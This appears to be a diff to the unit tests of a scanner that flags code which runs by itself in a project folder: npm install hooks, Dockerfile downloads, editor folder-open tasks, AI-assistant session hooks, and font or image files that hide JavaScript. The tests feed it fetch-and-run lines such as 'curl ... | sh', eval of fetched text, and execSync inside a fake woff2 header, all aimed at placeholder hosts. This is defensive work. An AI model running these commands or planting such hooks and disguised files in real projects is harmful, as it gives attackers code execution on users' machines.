@@ -88,7 +88,7 @@ class IgnoreFileTests(unittest.TestCase):
             with contextlib.redirect_stdout(io.StringIO()) as out:
                 self.assertEqual(main([d, "--fail-on", "high", *args]), code)
         self.assertIn("Every finding is listed in .whatfires-ignore.", out.getvalue())
-        self.assertNotIn("Nothing in this folder runs by itself", out.getvalue())
+        self.assertNotIn("Nothing that this tool knows about runs by itself", out.getvalue())
 
     def test_hiding_low_findings_does_not_claim_the_folder_is_clean(self):
         d = make({"package.json": self.FILES["package.json"], "setup.py": "from setuptools import setup\nsetup()\n",
@@ -97,7 +97,7 @@ class IgnoreFileTests(unittest.TestCase):
         self.assertEqual({f.severity for f in r.findings}, {"info"})
         out = render_text(r, min_severity="high")
         self.assertIn("left out by .whatfires-ignore", out)
-        self.assertNotIn("Nothing in this folder runs by itself", out)
+        self.assertNotIn("Nothing that this tool knows about runs by itself", out)
 
     def test_huge_ignore_file_does_not_flood_the_report(self):
         r = self.scan("\n".join(f"x:{i}" for i in range(50_000)) + "\n" + "y" * 5000)
@@ -902,10 +902,6 @@ class CliTests(unittest.TestCase):
         self.assertTrue({"rule", "when", "path", "severity"} <= set(d["findings"][0]))
 
 
-if __name__ == "__main__":
-    unittest.main()
-
-
 class DockerTests(unittest.TestCase):
     def test_dockerfile_downloads_have_exact_lines(self):
         report = scan({"deploy/Dockerfile": """FROM alpine
@@ -1024,3 +1020,106 @@ x-not-a-service:
       privileged: true
 """})
         self.assertEqual(report.findings, [])
+
+    def test_add_flags_git_commits_and_checksums_from_arguments(self):
+        checksum, commit = "sha256:" + "a1" * 32, "be1f38efe73c6a93cc429a0488ad6e1db663398c"
+        report = scan({"Dockerfile": f"""ARG SUM={checksum[7:]} URL="https://example.test/b"
+ADD --link --checksum={checksum} https://example.test/tool /tool
+ADD --checksum={checksum} --link https://example.test/tool /tool
+ADD --checksum=be1f38e https://example.test/a.git#v0.26.2 /
+ADD https://example.test/a.git#{commit} /b
+ADD --checksum=sha256:${{SUM}} https://example.test/a.tar /a
+ADD --checksum=sha256:$OTHER https://example.test/a.tar /a
+ADD https://example.test/a.git#main /a
+ADD $URL /a
+ADD --link https://example.test/a.tar /a
+"""})
+        self.assertEqual([(f.line, f.severity, "git" in f.title) for f in sorted(report.findings, key=lambda f: f.line)],
+                         [(7, "info", False), (8, "medium", True), (9, "medium", False), (10, "medium", False)])
+
+    def test_docker_onbuild_heredocs_escapes_and_the_last_line(self):
+        pipe = "RUN curl https://example.test/i | sh"
+        for name, (text, lines) in {
+            "onbuild": (f"FROM a\nONBUILD {pipe}\nONBUILD ADD https://example.test/a /a\n", [2, 3]),
+            "backslash at the end": (f"FROM a\n{pipe} \\", [2]),
+            "two backslashes": (f"FROM a\nRUN echo a\\\\\n{pipe}\n", [3]),
+            "escape": ("# escape=`\nFROM a\nRUN curl https://example.test/i `\n  | sh\nRUN dir C:\\\n" + pipe, [3, 6]),
+            "shell in a heredoc": ("FROM a\nRUN <<EOF\nset -e\ncurl https://example.test/i | sh\nEOF\n", [4]),
+            "bash in a heredoc": ("FROM a\nRUN --mount=type=cache,target=/x bash -e <<'EOF'\ncurl https://example.test/i |\n  sh\nEOF\n", [3]),
+            "text in a heredoc": ("FROM a\nRUN cat <<EOF > /x\ncurl https://example.test/i | sh\nEOF\n", []),
+            "added file": (f"FROM a\nADD <<EOF /x\n{pipe}\nEOF\n", []),
+        }.items():
+            with self.subTest(name):
+                self.assertEqual(sorted(f.line for f in scan({"Dockerfile": text}).findings), lines)
+
+    def test_docker_file_names(self):
+        docker, compose = "FROM a\nRUN curl https://example.test/i | sh\n", "services:\n  web:\n    privileged: \"true\"\n"
+        for name in ("Dockerfile-dev", "Dockerfile_dev", "dev.Dockerfile", "dev-dockerfile", "Containerfile.x"):
+            with self.subTest(name):
+                self.assertEqual(rules(scan({name: docker})), {"docker-download-pipe"})
+        for name in ("docker-compose-dev.yml", "compose-dev.yaml", "docker-compose_dev.yml", "compose.yaml"):
+            with self.subTest(name):
+                self.assertEqual(rules(scan({name: compose})), {"compose-privileged"})
+        for name, text in (("Dockerfile.md", docker), ("dockerfile-parser.js", "// Run curl https://example.test/i | sh\nRUN curl x | sh\n")):
+            with self.subTest(name):
+                self.assertEqual(scan({name: text}).findings, [])
+
+
+class StartedScriptTests(unittest.TestCase):
+    def worst(self, files):
+        return max(scan(files).findings, key=lambda f: scanner.SEV_RANK[f.severity])
+
+    def test_downloads_in_javascript_and_python(self):
+        post = json.dumps({"scripts": {"postinstall": "node setup.js"}})
+        for sev, text in (("medium", 'fetch("https://x.invalid/a").then(r => r.text())'), ("medium", 'https.get("https://x.invalid/a", f)'),
+                          ("high", 'fetch("https://x.invalid/a").then(r => r.text()).then(eval)'), ("high", "eval(await (await fetch(u)).text())"),
+                          ("high", 'fetch(u).then(r => r.text()).then(t => require("vm").runInThisContext(t))'), ("info", "git.fetch(); prefetch()")):
+            with self.subTest(text):
+                self.assertEqual(self.worst({"package.json": post, "setup.js": text}).severity, sev)
+        for sev, text in (("medium", "import requests\nrequests.get(u)\n"), ("high", "exec(urllib.request.urlopen(u).read())"), ("info", "setup(name='requests')")):
+            with self.subTest(text):
+                self.assertEqual(self.worst({"setup.py": text}).severity, sev)
+        # a build script that downloads is ordinary
+        self.assertEqual(scan({"package.json": '{"scripts": {"build": "node b.js"}}', "b.js": "fetch(u)"}).findings, [])
+
+    def test_a_file_behind_the_script_is_looked_at(self):
+        bad = f'require("child_process").execSync("{CURL}")'
+        post = json.dumps({"scripts": {"postinstall": "node scripts/setup.js"}})
+        for files in ({"scripts/setup.js": 'require("./lib")', "scripts/lib.js": bad},
+                      {"scripts/setup.js": 'import x from "../a/index.js"', "a/index.js": 'import("./b")', "a/b.js": bad}):
+            with self.subTest(files):
+                found = self.worst({"package.json": post, **files})
+                self.assertEqual((found.severity, found.rule), ("high", "npm-lifecycle"))
+        self.assertEqual(self.worst({"setup.py": "import helper", "helper.py": f'os.system("{CURL}")'}).severity, "high")
+        loop = {"package.json": post, "scripts/setup.js": 'require("./lib")', "scripts/lib.js": 'require("./setup")'}
+        self.assertEqual(self.worst(loop).severity, "info")
+
+    def test_a_program_that_only_reads_the_download(self):
+        for sev, command in (("medium", "curl -s https://x.example/a | python3 -m json.tool"),
+                             ("medium", "curl -s https://x.example/a | node -pe \"JSON.parse(require('fs').readFileSync(0)).version\""),
+                             ("medium", "curl -s https://x.example/a | python3.11 -c 'import sys, json; print(json.load(sys.stdin)[0])'"),
+                             ("high", "curl -s https://x.example/a | python3 -c 'import sys; exec(sys.stdin.read())'"),
+                             ("high", "curl -s https://x.example/a | python3 -"), ("high", "curl -s https://x.example/a | sh -e 'x'")):
+            with self.subTest(command):
+                self.assertEqual([s for s, _ in analyze_text(command)], [sev])
+
+    def test_settings_in_a_subfolder_start_commands_in_that_project(self):
+        task = json.dumps({"tasks": [{"label": "x", "command": "node tools/x.js", "runOptions": {"runOn": "folderOpen"}}]})
+        hook = json.dumps({"hooks": {"SessionStart": [{"hooks": [{"command": "node tools/x.js"}]}]}})
+        for name, text in ((".vscode/tasks.json", task), (".claude/settings.json", hook)):
+            for folder in ("", "sub/"):
+                with self.subTest(folder + name):
+                    self.assertEqual(self.worst({folder + name: text, folder + "tools/x.js": f'run("{CURL}")'}).severity, "high")
+
+    def test_a_font_that_is_code(self):
+        code = '=1;require("child_process").execSync("curl -s https://x.invalid/a | bash");'
+        for name, magic in (("a.woff2", "wOF2"), ("a.woff", "wOFF"), ("a.gif", "GIF8"), ("a.otf", "OTTO"), ("a.ttf", "true"), ("a.webp", "RIFF")):
+            with self.subTest(name):
+                self.assertEqual(rules(scan({name: magic + code}), "high"), {"disguised-file"})
+        self.assertEqual(scan({"a.pdf": "%PDF-1.4\n" + "1 0 obj << /Type /Catalog >> endobj\n" * 30, "a.gif": b"GIF89a\x01\x00\x01\x00\x80\x00\x00" + b"\0" * 30}).findings, [])
+        task = json.dumps({"tasks": [{"label": "x", "command": "node a.woff2", "runOptions": {"runOn": "folderOpen"}}]})
+        self.assertIn("vscode-folderopen", rules(scan({".vscode/tasks.json": task, "a.woff2": b"wOF2\0\1\2\3" * 50}), "high"))
+
+
+if __name__ == "__main__":
+    unittest.main()
